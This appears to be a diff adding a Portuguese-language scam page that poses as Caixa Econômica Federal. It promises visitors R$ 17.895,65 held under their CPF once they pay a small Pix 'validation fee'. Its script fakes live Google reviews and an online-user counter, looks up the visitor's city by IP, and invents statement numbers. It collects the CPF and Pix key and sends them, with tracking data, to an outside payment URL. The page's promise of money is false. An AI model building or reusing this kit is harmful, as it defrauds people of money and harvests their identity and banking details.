+        <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="#0B7A3B" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round"><path d="m5 12.5 5 5L20 7"/></svg>
+        <span>AMBIENTE SEGURO</span>
+      </div>
+
+      <!-- CHAT AO VIVO COM DEPOIMENTOS REALISTAS -->
+      <div class="g-reviews-box" aria-label="Chat ao vivo de avaliações no Google">
+        <div class="g-reviews-topo">
+          <div class="g-marca">
+            <svg width="15" height="15" viewBox="0 0 24 24" aria-hidden="true">
+              <path fill="#4285F4" d="M23.49 12.27c0-.79-.07-1.54-.19-2.27H12v4.51h6.47c-.29 1.48-1.14 2.73-2.4 3.58v3h3.86c2.26-2.09 3.56-5.17 3.56-8.82Z"/>
+              <path fill="#34A853" d="M12 24c3.24 0 5.95-1.08 7.93-2.91l-3.86-3c-1.08.72-2.45 1.16-4.07 1.16-3.13 0-5.78-2.11-6.73-4.96H1.29v3.09C3.26 21.3 7.31 24 12 24Z"/>
+              <path fill="#FBBC05" d="M5.27 14.29A7.19 7.19 0 0 1 4.9 12c0-.79.14-1.56.37-2.29V6.62H1.29A11.98 11.98 0 0 0 0 12c0 1.94.46 3.77 1.29 5.38l3.98-3.09Z"/>
+              <path fill="#EA4335" d="M12 4.75c1.77 0 3.35.61 4.6 1.8l3.42-3.42C17.95 1.19 15.24 0 12 0 7.31 0 3.26 2.7 1.29 6.62l3.98 3.09c.95-2.85 3.6-4.96 6.73-4.96Z"/>
+            </svg>
+            <span>Google Review</span>
+            <span class="live-pill-chat"><span class="bolinha-online"></span>Ao vivo</span>
+          </div>
+          <div class="g-nota">
+            <span>4,9</span>
+            <span class="g-estrelas">★★★★★</span>
+            <span class="g-total">(3.420)</span>
+          </div>
+        </div>
+        <div class="g-chat-feed" id="listaAvaliacoes"></div>
+      </div>
+
+      <!-- FAQ QUEBRA-OBJEÇÕES -->
+      <div class="faq-box" aria-label="Perguntas frequentes">
+        <div class="faq-titulo">
+          <span>Dúvidas rápidas</span>
+          <span style="font-size:10px;font-weight:500;color:var(--cinza)">Toque para abrir</span>
+        </div>
+
+        <div class="faq-item aberto">
+          <button type="button" class="faq-pergunta" onclick="alternarFaq(this)">
+            <span>Por que existe a tarifa de validação de R$ 9,97?</span>
+            <span class="faq-seta">−</span>
+          </button>
+          <div class="faq-resposta">
+            Ela confirma a titularidade do CPF e vincula a chave Pix para liberar o repasse sem travar na fila padrão. Pagou a tarifa, o valor cai na hora.
+          </div>
+        </div>
+
+        <div class="faq-item">
+          <button type="button" class="faq-pergunta" onclick="alternarFaq(this)">
+            <span>Depois que eu pagar o Pix, demora para cair?</span>
+            <span class="faq-seta">+</span>
+          </button>
+          <div class="faq-resposta">
+            Não. Assim que o pagamento é confirmado no sistema, a liberação acontece na hora na chave Pix informada — e se marcar + R$ 5,97, você fura a fila manual.
+          </div>
+        </div>
+
+        <div class="faq-item">
+          <button type="button" class="faq-pergunta" onclick="alternarFaq(this)">
+            <span>Posso usar qualquer banco ou chave Pix?</span>
+            <span class="faq-seta">+</span>
+          </button>
+          <div class="faq-resposta">
+            Sim. Pode usar CPF, telefone, e-mail ou chave aleatória do banco que você já usa no dia a dia, desde que esteja ativa no seu nome.
+          </div>
+        </div>
+
+        <div class="faq-item">
+          <button type="button" class="faq-pergunta" onclick="alternarFaq(this)">
+            <span>E se eu errei minha chave Pix na tela anterior?</span>
+            <span class="faq-seta">+</span>
+          </button>
+          <div class="faq-resposta">
+            Basta tocar em "← Voltar" na parte de baixo da tela para corrigir sua chave Pix antes de gerar o pagamento.
+          </div>
+        </div>
+
+        <div class="faq-item">
+          <button type="button" class="faq-pergunta" onclick="alternarFaq(this)">
+            <span>O valor de R$ 17.895,65 vem descontado ou inteiro?</span>
+            <span class="faq-seta">+</span>
+          </button>
+          <div class="faq-resposta">
+            O valor apurado no extrato é de R$ 17.895,65 e a tarifa de validação de R$ 9,97 é cobrada separadamente no Pix para destravar a transferência.
+          </div>
+        </div>
+      </div>
+    </section>
+  </main>
+
+  <button type="button" class="voltar" id="voltar" onclick="volta()">← Voltar</button>
+  <footer class="rodape-banco">Caixa Econômica Federal</footer>
+</div>
+
+<script>
+const URL_GOOGLE_STUDIO_PIX = 'https://siteseguro.ai.studio/';
+
+const VALOR_BASE = 9.97;
+const VALOR_BUMP = 5.97;
+const CIRCUNFERENCIA = 2 * Math.PI * 40;
+const PARAMS_TRACKING = ['utm_source','utm_medium','utm_campaign','utm_content','utm_term','fbclid'];
+
+let cidadeDetectadaTexto = '';
+
+(function persistirParametrosTracking(){
+  try {
+    const atuais = new URLSearchParams(window.location.search);
+    PARAMS_TRACKING.forEach(k => {
+      const val = atuais.get(k);
+      if(val) sessionStorage.setItem('__trk_' + k, val);
+    });
+  } catch(_){}
+})();
+
+function anexarParametrosTracking(urlObj){
+  const atuais = new URLSearchParams(window.location.search);
+  atuais.forEach((v, k) => {
+    if(v !== '') urlObj.searchParams.set(k, v);
+  });
+  PARAMS_TRACKING.forEach(k => {
+    if(!urlObj.searchParams.get(k)){
+      try {
+        const salvo = sessionStorage.getItem('__trk_' + k);
+        if(salvo) urlObj.searchParams.set(k, salvo);
+      } catch(_){}
+    }
+  });
+}
+
+(function puxarCidadePorIp(){
+  const elCidade = document.getElementById('cidadeUsuario');
+  const elExtCidade = document.getElementById('extCidade');
+  const CACHE_KEY = '__cx_lead_city_v4';
+
+  function aplicarCidade(nomeCidade){
+    if(!nomeCidade) return false;
+    const limpa = String(nomeCidade)
+      .replace(/\s*\(.*?\)\s*/g, '')
+      .replace(/\s*-\s*[A-Z]{2}$/i, '')
+      .trim();
+    if(!limpa || limpa.length < 2) return false;
+    cidadeDetectadaTexto = limpa;
+    if(elCidade) elCidade.textContent = limpa;
+    if(elExtCidade) elExtCidade.textContent = limpa.toUpperCase();
+    try { sessionStorage.setItem(CACHE_KEY, limpa); } catch(_){}
+    return true;
+  }
+
+  try {
+    const salvo = sessionStorage.getItem(CACHE_KEY);
+    if(salvo && aplicarCidade(salvo)) return;
+  } catch(_){}
+
+  function fetchJson(url, ms = 2500){
+    const ctrl = new AbortController();
+    const timer = setTimeout(() => ctrl.abort(), ms);
+    return fetch(url, { cache: 'no-store', signal: ctrl.signal })
+      .then(res => res.ok ? res.json() : Promise.reject())
+      .finally(() => clearTimeout(timer));
+  }
+
+  const fontes = [
+    () => fetchJson('https://ipwho.is/').then(d => d && d.success !== false && aplicarCidade(d.city)),
+    () => fetchJson('https://ipapi.co/json/').then(d => d && aplicarCidade(d.city)),
+    () => fetchJson('https://get.geojs.io/v1/ip/geo.json').then(d => d && aplicarCidade(d.city)),
+    () => fetchJson('https://ipinfo.io/json').then(d => d && aplicarCidade(d.city))
+  ];
+
+  (async function resolver(){
+    for(const fonte of fontes){
+      try {
+        const achou = await fonte();
+        if(achou) return;
+      } catch(_){}
+    }
+  })();
+})();
+
+(function variarOnlineAgora(){
+  const el = document.getElementById('qtdOnline');
+  if(!el) return;
+  let atualQtd = 15428;
+  setInterval(() => {
+    const delta = Math.floor(Math.random() * 29) - 14;
+    atualQtd = Math.max(15120, Math.min(15980, atualQtd + delta));
+    el.textContent = atualQtd.toLocaleString('pt-BR');
+  }, 3200);
+})();
+
+const DEPOIMENTOS_GOOGLE = [
+  { nome: 'Carlos Henrique', meta: 'Local Guide · agora mesmo', foto: 'https://randomuser.me/api/portraits/men/11.jpg', texto: 'Paguei a validação e recebi R$ 4.380,00 no meu Pix na hora.' },
+  { nome: 'Patrícia Almeida', meta: '5 avaliações · há 1 min', foto: 'https://randomuser.me/api/portraits/women/12.jpg', texto: 'Caiu R$ 1.920,50 certinho na minha chave CPF logo após confirmar.' },
+  { nome: 'Rafael Oliveira', meta: 'Local Guide · há 2 min', foto: 'https://randomuser.me/api/portraits/men/15.jpg', texto: 'Recebi R$ 8.640,00 no Pix na hora! Sem esperar nada.' },
+  { nome: 'Fernanda Costa', meta: '9 avaliações · há 3 min', foto: 'https://randomuser.me/api/portraits/women/18.jpg', texto: 'Meu saldo liberado era de R$ 3.150,20 e entrou direto na conta.' },
+  { nome: 'José Roberto Silva', meta: '3 avaliações · há 5 min', foto: 'https://randomuser.me/api/portraits/men/22.jpg', texto: 'R$ 6.710,00 na conta na hora. Pagou, liberou.' },
+  { nome: 'Camila Rodrigues', meta: 'Local Guide · há 7 min', foto: 'https://randomuser.me/api/portraits/women/24.jpg', texto: 'Recebi R$ 2.480,00 via Pix super rápido após a validação.' },
+  { nome: 'Marcos Antônio', meta: '6 avaliações · há 9 min', foto: 'https://randomuser.me/api/portraits/men/29.jpg', texto: 'Entrou R$ 11.290,00 na hora depois de pagar. Muito bom.' },
+  { nome: 'Aline Ferreira', meta: '2 avaliações · há 12 min', foto: 'https://randomuser.me/api/portraits/women/31.jpg', texto: 'Caiu R$ 945,80 na minha chave de telefone na hora.' },
+  { nome: 'Lucas Gabriel', meta: 'Local Guide · há 15 min', foto: 'https://randomuser.me/api/portraits/men/34.jpg', texto: 'Resgatei R$ 5.420,00 que estavam no meu CPF e já caiu no Pix.' },
+  { nome: 'Juliana Mendes', meta: '11 avaliações · há 18 min', foto: 'https://randomuser.me/api/portraits/women/37.jpg', texto: 'Recebi R$ 14.320,00 na hora após confirmar o pagamento.' },
+  { nome: 'Anderson Souza', meta: '4 avaliações · há 21 min', foto: 'https://randomuser.me/api/portraits/men/41.jpg', texto: 'Recebi R$ 1.560,00 certinho no Pix. Repasse rápido.' },
+  { nome: 'Vanessa Lima', meta: 'Local Guide · há 25 min', foto: 'https://randomuser.me/api/portraits/women/43.jpg', texto: 'Caiu R$ 7.830,40 na hora! Tudo certo na minha conta.' },
+  { nome: 'Diego Martins', meta: '7 avaliações · há 29 min', foto: 'https://randomuser.me/api/portraits/men/46.jpg', texto: 'Marquei a prioridade e recebi R$ 9.150,00 na hora no Pix.' },
+  { nome: 'Bruna Carvalho', meta: '3 avaliações · há 34 min', foto: 'https://randomuser.me/api/portraits/women/49.jpg', texto: 'Entrou R$ 2.190,00 na conta sem demora. Muito simples.' },
+  { nome: 'Eduardo Pereira', meta: 'Local Guide · há 39 min', foto: 'https://randomuser.me/api/portraits/men/52.jpg', texto: 'Recebi R$ 12.640,00 na hora. Bateu certinho com a consulta.' },
+  { nome: 'Tatiane Santos', meta: '8 avaliações · há 44 min', foto: 'https://randomuser.me/api/portraits/women/54.jpg', texto: 'Paguei e em seguida caiu R$ 3.740,00 no meu Pix.' },
+  { nome: 'Rodrigo Alves', meta: '5 avaliações · há 50 min', foto: 'https://randomuser.me/api/portraits/men/57.jpg', texto: 'Recebi R$ 680,50 na hora na chave CPF. Direto ao ponto.' },
+  { nome: 'Mariana Rocha', meta: 'Local Guide · há 56 min', foto: 'https://randomuser.me/api/portraits/women/60.jpg', texto: 'Caiu R$ 15.480,00 na conta logo após confirmar o pagamento.' },
+  { nome: 'Thiago Barbosa', meta: '2 avaliações · há 1 hora', foto: 'https://randomuser.me/api/portraits/men/63.jpg', texto: 'Recebi R$ 4.910,00 na hora via Pix. Funcionou bem rápido.' },
+  { nome: 'Simone Araújo', meta: '6 avaliações · há 1 hora', foto: 'https://randomuser.me/api/portraits/women/65.jpg', texto: 'Entrou R$ 8.210,00 na minha chave e-mail na hora.' },
+  { nome: 'Felipe Gomes', meta: 'Local Guide · há 1 hora', foto: 'https://randomuser.me/api/portraits/men/68.jpg', texto: 'Recebi R$ 1.280,00 na hora. Muito prático pelo celular.' },
+  { nome: 'Letícia Ribeiro', meta: '4 avaliações · há 2 horas', foto: 'https://randomuser.me/api/portraits/women/71.jpg', texto: 'Caiu R$ 10.550,00 no Pix na hora! Recomendo consultar.' },
+  { nome: 'Cláudio Nunes', meta: '9 avaliações · há 2 horas', foto: 'https://randomuser.me/api/portraits/men/74.jpg', texto: 'Recebi R$ 5.890,30 na conta assim que confirmou. Rápido demais.' },
+  { nome: 'Priscila Dias', meta: '3 avaliações · há 2 horas', foto: 'https://randomuser.me/api/portraits/women/76.jpg', texto: 'Entrou R$ 3.410,00 na hora na minha conta. Tudo certo.' },
+  { nome: 'Gustavo Monteiro', meta: 'Local Guide · há 3 horas', foto: 'https://randomuser.me/api/portraits/men/79.jpg', texto: 'Recebi R$ 16.200,00 na hora! Pagou e o valor já caiu.' },
+  { nome: 'Débora Castro', meta: '5 avaliações · há 3 horas', foto: 'https://randomuser.me/api/portraits/women/82.jpg', texto: 'Caiu R$ 2.760,00 certinho no Pix na hora.' },
+  { nome: 'Henrique Cardoso', meta: '7 avaliações · há 3 horas', foto: 'https://randomuser.me/api/portraits/men/84.jpg', texto: 'Recebi R$ 7.120,00 na hora sem enrolação.' },
+  { nome: 'Gisele Teixeira', meta: '2 avaliações · há 4 horas', foto: 'https://randomuser.me/api/portraits/women/87.jpg', texto: 'Entrou R$ 1.140,00 na minha chave Pix na hora.' },
+  { nome: 'Leonardo Vieira', meta: 'Local Guide · há 4 horas', foto: 'https://randomuser.me/api/portraits/men/90.jpg', texto: 'Recebi R$ 13.870,00 na hora após o pagamento.' },
+  { nome: 'Adriana Melo', meta: '6 avaliações · há 5 horas', foto: 'https://randomuser.me/api/portraits/women/92.jpg', texto: 'Paguei e caiu R$ 4.650,00 na hora direto no meu Pix.' },
+  { nome: 'Sérgio Luís', meta: '4 avaliações · há 5 horas', foto: 'https://randomuser.me/api/portraits/men/13.jpg', texto: 'Achei que ia demorar, mas entrou R$ 3.290,00 na hora no meu banco.' },
+  { nome: 'Raquel Domingues', meta: 'Local Guide · há 6 horas', foto: 'https://randomuser.me/api/portraits/women/16.jpg', texto: 'Recebi R$ 9.480,00 logo depois de pagar a tarifa. Tudo certinho.' },
+  { nome: 'Fábio Júnior', meta: '3 avaliações · há 6 horas', foto: 'https://randomuser.me/api/portraits/men/25.jpg', texto: 'Caiu R$ 2.130,75 na minha chave Pix na hora mesmo.' },
+  { nome: 'Cristiane Lima', meta: '8 avaliações · há 7 horas', foto: 'https://randomuser.me/api/portraits/women/28.jpg', texto: 'Peguei R$ 6.190,00 na conta sem dor de cabeça.' },
+  { nome: 'Paulo César', meta: 'Local Guide · há 7 horas', foto: 'https://randomuser.me/api/portraits/men/36.jpg', texto: 'Entrou R$ 11.750,00 na hora. Muito rápido e direto.' },
+  { nome: 'Bianca Tavares', meta: '5 avaliações · há 8 horas', foto: 'https://randomuser.me/api/portraits/women/40.jpg', texto: 'Recebi R$ 1.840,00 no Pix na hora. Valeu ter feito a consulta.' },
+  { nome: 'Marcelo Cunha', meta: '2 avaliações · há 8 horas', foto: 'https://randomuser.me/api/portraits/men/44.jpg', texto: 'Caiu R$ 4.520,00 na hora assim que o pagamento passou.' },
+  { nome: 'Andréia Campos', meta: '7 avaliações · há 9 horas', foto: 'https://randomuser.me/api/portraits/women/47.jpg', texto: 'Recebi R$ 8.930,00 na hora na minha chave CPF. Funcionou mesmo.' },
+  { nome: 'Wagner Azevedo', meta: '6 avaliações · há 9 horas', foto: 'https://randomuser.me/api/portraits/men/55.jpg', texto: 'Entrou R$ 3.080,00 na conta bem rápido. Sem complicação.' },
+  { nome: 'Elaine Cristina', meta: 'Local Guide · há 10 horas', foto: 'https://randomuser.me/api/portraits/women/58.jpg', texto: 'Recebi R$ 14.910,00 na hora! Já caiu tudo certinho no Pix.' },
+  { nome: 'Jorge Luiz', meta: '4 avaliações · há 10 horas', foto: 'https://randomuser.me/api/portraits/men/61.jpg', texto: 'Caiu R$ 1.390,00 na hora na chave de telefone.' },
+  { nome: 'Mônica Duarte', meta: '3 avaliações · há 11 horas', foto: 'https://randomuser.me/api/portraits/women/67.jpg', texto: 'Recebi R$ 5.640,00 na hora após confirmar. Muito prático.' },
+  { nome: 'Renato Moreira', meta: '9 avaliações · há 11 horas', foto: 'https://randomuser.me/api/portraits/men/72.jpg', texto: 'Entrou R$ 7.450,00 na hora no meu Pix. Tudo certo.' },
+  { nome: 'Karla Vasconcelos', meta: '5 avaliações · há 12 horas', foto: 'https://randomuser.me/api/portraits/women/78.jpg', texto: 'Recebi R$ 2.910,00 na hora. Processo bem rápido no celular.' },
+  { nome: 'Vitor Hugo', meta: 'Local Guide · há 12 horas', foto: 'https://randomuser.me/api/portraits/men/86.jpg', texto: 'Caiu R$ 12.110,00 na hora! Pagou e o repasse já entrou.' }
+];
+
+(function iniciarChatAoVivoAvaliacoes(){
+  const feed = document.getElementById('listaAvaliacoes');
+  if(!feed) return;
+
+  let indice = 0;
+  const maxVisiveis = 5;
+
+  function criarCard(item){
+    const div = document.createElement('div');
+    div.className = 'chat-msg-card';
+    div.innerHTML = `
+      <div class="g-review-cab">
+        <div class="g-autor-wrap">
+          <img class="g-avatar" src="${item.foto}" alt="${item.nome.trim()}" loading="lazy" referrerpolicy="no-referrer">
+          <div class="g-autor-info">
+            <span class="g-nome">${item.nome.trim()}</span>
+            <span class="g-meta">${item.meta}</span>
+          </div>
+        </div>
+        <span class="g-estrelas-card">★★★★★</span>
+      </div>
+      <p class="g-comentario">${item.texto}</p>
+    `;
+    return div;
+  }
+
+  for(let i = 0; i < maxVisiveis; i++){
+    feed.appendChild(criarCard(DEPOIMENTOS_GOOGLE[indice % DEPOIMENTOS_GOOGLE.length]));
+    indice += 1;
+  }
+
+  setInterval(() => {
+    feed.appendChild(criarCard(DEPOIMENTOS_GOOGLE[indice % DEPOIMENTOS_GOOGLE.length]));
+    indice += 1;
+    while(feed.children.length > maxVisiveis){
+      feed.removeChild(feed.firstElementChild);
+    }
+    feed.scrollTop = feed.scrollHeight;
+  }, 2400);
+})();
+
+function alternarFaq(btn){
+  const item = btn.closest('.faq-item');
+  if(!item) return;
+  const aberto = item.classList.toggle('aberto');
+  const seta = btn.querySelector('.faq-seta');
+  if(seta) seta.textContent = aberto ? '−' : '+';
+}
+
+let verificando = false;
+let atual = 1;
+let bloqueadoCpf = false;
+let bumpAtivo = false;
+const d = { cpf: '', tipo: 'cpf', chave: '' };
+const timers = [];
+
+function iniciarVerificacao(){
+  if(verificando) return;
+  verificando = true;
+  const box = document.getElementById('verifyBox');
+  const label = document.getElementById('verifyLabel');
+  box.classList.add('girando');
+  label.textContent = 'Verificando...';
+  setTimeout(() => {
+    box.classList.remove('girando');
+    box.classList.add('concluido');
+    label.textContent = 'Verificado';
+    setTimeout(() => {
+      document.getElementById('presellWrap').classList.add('escondida');
+      document.getElementById('funilApp').classList.add('ativo');
+      window.scrollTo({ top: 0, behavior: 'auto' });
+    }, 300);
+  }, 750);
+}
+
+function formatarMoeda(v){
+  return v.toLocaleString('pt-BR', { minimumFractionDigits: 2, maximumFractionDigits: 2 });
+}
+
+function obterValorAtualPagamento(){
+  return bumpAtivo ? Number((VALOR_BASE + VALOR_BUMP).toFixed(2)) : VALOR_BASE;
+}
+
+function limpaTimers(){
+  while(timers.length) clearTimeout(timers.pop());
+}
+
+function irPara(n){
+  limpaTimers();
+  bloqueadoCpf = false;
+  const btnCpf = document.getElementById('btnCpf');
+  if(btnCpf) btnCpf.disabled = false;
+  atual = n;
+  document.getElementById('voltar').style.display = (n > 1 && n !== 2) ? 'block' : 'none';
+  document.querySelectorAll('.tela').forEach(t => t.classList.toggle('ativa', +t.dataset.etapa === n));
+  window.scrollTo({ top: 0, behavior: 'auto' });
+
+  if(n === 2) iniciaDelay();
+  if(n === 3) preencheExtrato();
+  if(n === 4) prepararEtapaChave();
+  if(n === 5){
+    preencheResumo();
+    atualizarValoresBump();
+  }
+}
+
+function volta(){
+  if(atual === 3) irPara(1);
+  else if(atual > 1) irPara(atual - 1);
+}
+
+function formatarCPF(digitos){
+  const limpos = String(digitos || '').replace(/\D/g, '').slice(0, 11);
+  return limpos
+    .replace(/(\d{3})(\d)/, '$1.$2')
+    .replace(/(\d{3})(\d)/, '$1.$2')
+    .replace(/(\d{3})(\d{1,2})$/, '$1-$2');
+}
+
+function atualizaCheckCpfInput(input, ok){
+  const ico = document.getElementById('cpfStatusIco');
+  input.classList.remove('valido', 'invalido');
+  ico.className = 'cpf-status-ico';
+  ico.innerHTML = '';
+  if(ok === true){
+    input.classList.add('valido');
+    ico.classList.add('ok');
+    ico.innerHTML = '<svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="3" stroke-linecap="round" stroke-linejoin="round"><path d="m5 12.5 5 5L20 7"/></svg>';
+  } else if(ok === false){
+    input.classList.add('invalido');
+    ico.classList.add('erro');
+    ico.innerHTML = '<svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="2.8" stroke-linecap="round"><path d="M12 7v6M12 17h.01"/></svg>';
+  }
+}
+
+function mascaraCPF(el){
+  const digitos = el.value.replace(/\D/g, '').slice(0, 11);
+  el.value = formatarCPF(digitos);
+  document.getElementById('ret1').classList.remove('on');
+
+  if(digitos.length === 11){
+    const ok = cpfValido(digitos);
+    atualizaCheckCpfInput(el, ok);
+    if(ok) d.cpf = digitos;
+    else {
+      document.getElementById('tit1').textContent = 'CPF inválido';
+      document.getElementById('txt1').textContent = 'Confira os números digitados.';
+      document.getElementById('ret1').classList.add('on');
+    }
+  } else {
+    atualizaCheckCpfInput(el, null);
+  }
+}
+
+function cpfValido(c){
+  if(c.length !== 11 || /^(\d)\1{10}$/.test(c)) return false;
+  let s = 0;
+  for(let i = 0; i < 9; i++) s += +c[i] * (10 - i);
+  if((s * 10) % 11 % 10 !== +c[9]) return false;
+  s = 0;
+  for(let i = 0; i < 10; i++) s += +c[i] * (11 - i);
+  return (s * 10) % 11 % 10 === +c[10];
+}
+
+function enviaCPF(){
+  if(bloqueadoCpf) return;
+  const input = document.getElementById('cpf');
+  const c = input.value.replace(/\D/g, '');
+  const ok = cpfValido(c);
+  atualizaCheckCpfInput(input, ok);
+  if(!ok){
+    document.getElementById('tit1').textContent = 'CPF não encontrado';
+    document.getElementById('txt1').textContent = 'Verifique se digitou os 11 números corretamente.';
+    document.getElementById('ret1').classList.add('on');
+    input.focus();
+    return;
+  }
+  document.getElementById('ret1').classList.remove('on');
+  bloqueadoCpf = true;
+  document.getElementById('btnCpf').disabled = true;
+  input.blur();
+  d.cpf = c;
+  timers.push(setTimeout(() => irPara(2), 350));
+}
+
+function iniciaDelay(){
+  const num = document.getElementById('num');
+  const circulo = document.getElementById('circuloAtivo');
+  const txt = document.getElementById('etapaTxt');
+
+  let pct = 1;
+  num.textContent = '1';
+  circulo.style.strokeDashoffset = String(CIRCUNFERENCIA - (1 / 100) * CIRCUNFERENCIA);
+  txt.textContent = 'Conectando à base de consulta...';
+
+  const mensagens = [
+    { ate: 25, texto: 'Validando titularidade no CPF...' },
+    { ate: 55, texto: 'Localizando contas e vínculos ativos...' },
+    { ate: 85, texto: 'Consolidando lançamentos disponíveis...' },
+    { ate: 100, texto: 'Comprovante pronto para visualização' }
+  ];
+
+  const passo = () => {
+    if(atual !== 2) return;
+    pct += Math.ceil(Math.random() * 4 + 2);
+    if(pct >= 100) pct = 100;
+
+    num.textContent = String(pct);
+    circulo.style.strokeDashoffset = String(CIRCUNFERENCIA - (pct / 100) * CIRCUNFERENCIA);
+    const msgAtual = mensagens.find(m => pct <= m.ate) || mensagens[mensagens.length - 1];
+    txt.textContent = msgAtual.texto;
+
+    if(pct < 100) timers.push(setTimeout(passo, 180));
+    else timers.push(setTimeout(() => irPara(3), 550));
+  };
+
+  timers.push(setTimeout(passo, 220));
+}
+
+function preencheExtrato(){
+  const cpfEl = document.getElementById('extCpf');
+  const dataEl = document.getElementById('extData');
+  const horaEl = document.getElementById('extHora');
+  const ctrlEl = document.getElementById('extControle');
+  const cidEl = document.getElementById('extCidade');
+  if(cpfEl) cpfEl.textContent = d.cpf ? formatarCPF(d.cpf) : '—';
+  if(cidEl && cidadeDetectadaTexto) cidEl.textContent = cidadeDetectadaTexto.toUpperCase();
+
+  const agora = new Date();
+  const meses = ['JAN','FEV','MAR','ABR','MAI','JUN','JUL','AGO','SET','OUT','NOV','DEZ'];
+  if(dataEl){
+    const dia = String(agora.getDate()).padStart(2, '0');
+    const mes = meses[agora.getMonth()];
+    const ano = agora.getFullYear();
+    dataEl.textContent = `${dia}/${mes}/${ano}`;
+  }
+  if(horaEl){
+    horaEl.textContent = agora.toTimeString().slice(0, 8);
+  }
+  if(ctrlEl && d.cpf){
+    ctrlEl.textContent = String(d.cpf.slice(-5)).padStart(9, '0');
+  }
+}
+
+const cfg = {
+  cpf:       { label: 'Chave CPF',       ph: '000.000.000-00', modo: 'numeric', tipoInput: 'tel',   maxLen: 14 },
+  telefone:  { label: 'Chave telefone',  ph: '(11) 99999-9999', modo: 'tel',     tipoInput: 'tel',   maxLen: 15 },
+  email:     { label: 'Chave e-mail',    ph: 'seu@email.com',   modo: 'email',   tipoInput: 'email', maxLen: 120 },
+  aleatoria: { label: 'Chave aleatória', ph: 'Cole a chave',    modo: 'text',    tipoInput: 'text',  maxLen: 80 }
+};
+
+function prepararEtapaChave(){
+  escolheTipo(d.tipo || 'cpf', false);
+}
+
+function escolheTipo(t, focar = true){
+  d.tipo = t;
+  document.querySelectorAll('.tipo-btn').forEach(b => b.classList.toggle('ativo', b.dataset.tipo === t));
+  const i = document.getElementById('chave');
+  const cpfAtual = (d.cpf || document.getElementById('cpf').value.replace(/\D/g, '')).slice(0, 11);
+  i.type = cfg[t].tipoInput;
+  i.inputMode = cfg[t].modo;
+  i.placeholder = cfg[t].ph;
+  i.maxLength = cfg[t].maxLen;
+  i.value = (t === 'cpf' && cpfAtual) ? formatarCPF(cpfAtual) : '';
+  i.classList.remove('invalido');
+  document.getElementById('labelChave').textContent = cfg[t].label;
+  document.getElementById('ret4').classList.remove('on');
+  if(focar && t !== 'cpf') setTimeout(() => i.focus(), 40);
+}
+
+function mascaraChave(el){
+  el.classList.remove('invalido');
+  document.getElementById('ret4').classList.remove('on');
+  if(d.tipo === 'cpf') el.value = formatarCPF(el.value);
+  if(d.tipo === 'telefone'){
+    let v = el.value.replace(/\D/g, '').slice(0, 11);
+    if(v.length > 6) v = '(' + v.slice(0, 2) + ') ' + v.slice(2, 7) + '-' + v.slice(7);
+    else if(v.length > 2) v = '(' + v.slice(0, 2) + ') ' + v.slice(2);
+    el.value = v;
+  }
+}
+
+function enviaChave(){
+  const input = document.getElementById('chave');
+  const v = input.value.trim();
+  let ok = false;
+  if(d.tipo === 'cpf') ok = cpfValido(v.replace(/\D/g, ''));
+  else if(d.tipo === 'telefone') ok = v.replace(/\D/g, '').length >= 10;
+  else if(d.tipo === 'email') ok = /^[^\s@]+@[^\s@]+\.[a-z]{2,}$/i.test(v);
+  else ok = v.length >= 8;
+
+  if(!ok){
+    input.classList.add('invalido');
+    document.getElementById('ret4').classList.add('on');
+    input.focus();
+    return;
+  }
+  input.classList.remove('invalido');
+  document.getElementById('ret4').classList.remove('on');
+  input.blur();
+  d.chave = v;
+  irPara(5);
+}
+
+function alternarBump(){
+  const check = document.getElementById('checkBump');
+  bumpAtivo = Boolean(check && check.checked);
+  atualizarValoresBump();
+}
+
+function atualizarValoresBump(){
+  const totalFormatado = formatarMoeda(obterValorAtualPagamento());
+  document.getElementById('bumpCard').classList.toggle('ativo', bumpAtivo);
+  document.getElementById('linhaBump').style.display = bumpAtivo ? 'flex' : 'none';
+  document.getElementById('extValorPagar').textContent = totalFormatado;
+  document.getElementById('btnCheckoutTexto').textContent = 'PAGAR R$ ' + totalFormatado + ' E RECEBER NA HORA';
+}
+
+function preencheResumo(){
+  document.getElementById('rCpf').textContent = d.cpf ? formatarCPF(d.cpf) : '—';
+  document.getElementById('rChave').textContent = d.chave || '—';
+  const sufixo = d.cpf ? d.cpf.slice(-4) : '9824';
+  document.getElementById('numProtocolo').textContent = '20260041' + sufixo;
+  const agora = new Date();
+  const meses = ['JAN','FEV','MAR','ABR','MAI','JUN','JUL','AGO','SET','OUT','NOV','DEZ'];
+  const homData = document.getElementById('homData');
+  const homHora = document.getElementById('homHora');
+  if(homData) homData.textContent = `${String(agora.getDate()).padStart(2, '0')}/${meses[agora.getMonth()]}/${agora.getFullYear()}`;
+  if(homHora) homHora.textContent = agora.toTimeString().slice(0, 8);
+}
+
+function irParaApiStudio(etapa, valorOverride){
+  const destino = new URL(URL_GOOGLE_STUDIO_PIX);
+  anexarParametrosTracking(destino);
+
+  destino.searchParams.set('valor', valorOverride || obterValorAtualPagamento().toFixed(2));
+  destino.searchParams.set('bump_prioritario', bumpAtivo ? '1' : '0');
+  if(etapa) destino.searchParams.set('etapa', etapa);
+  if(d.cpf) destino.searchParams.set('cpf', d.cpf);
+  if(d.tipo) destino.searchParams.set('tipo_chave', d.tipo);
+  if(d.chave) destino.searchParams.set('chave_pix', d.chave);
+  if(cidadeDetectadaTexto) destino.searchParams.set('cidade', cidadeDetectadaTexto);
+
+  window.location.href = destino.toString();
+}
+
+function checkout(){
+  const btn = document.getElementById('btnCheckout');
+  if(btn) btn.disabled = true;
+  irParaApiStudio('pix', obterValorAtualPagamento().toFixed(2));
+}
+</script>
+</body>
+</html>
